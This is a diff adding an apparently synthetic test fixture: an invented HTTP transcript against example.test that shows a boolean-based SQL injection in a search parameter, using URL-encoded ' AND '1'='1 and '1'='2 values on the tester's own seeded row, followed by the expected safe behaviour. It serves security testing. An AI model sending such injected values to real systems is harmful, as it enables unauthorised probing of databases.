@@ -1,0 +1,27 @@
+SYNTHETIC FIXTURE — invented transcript, example.test is not a real
+service. Shape: SQL injection in a search parameter, proven by a
+boolean differential on the researcher's own seeded rows only.
+
+--- request (own test account, seeded row "own-row-1") ---
+GET /api/search?q=own-row-1%27%20AND%20%271%27%3D%271 HTTP/1.1
+Host: app.example.test
+Authorization: Bearer [REDACTED]
+
+--- response ---
+HTTP/1.1 200 OK
+
+{"results": [{"name": "own-row-1"}]}
+
+--- request (false condition) ---
+GET /api/search?q=own-row-1%27%20AND%20%271%27%3D%272 HTTP/1.1
+Host: app.example.test
+Authorization: Bearer [REDACTED]
+
+--- response ---
+HTTP/1.1 200 OK
+
+{"results": []}
+
+Expected safe behavior: both queries treat the input as a literal
+string and return the same (empty) result set. Proof stops at the
+differential; no data extraction, no schema enumeration.
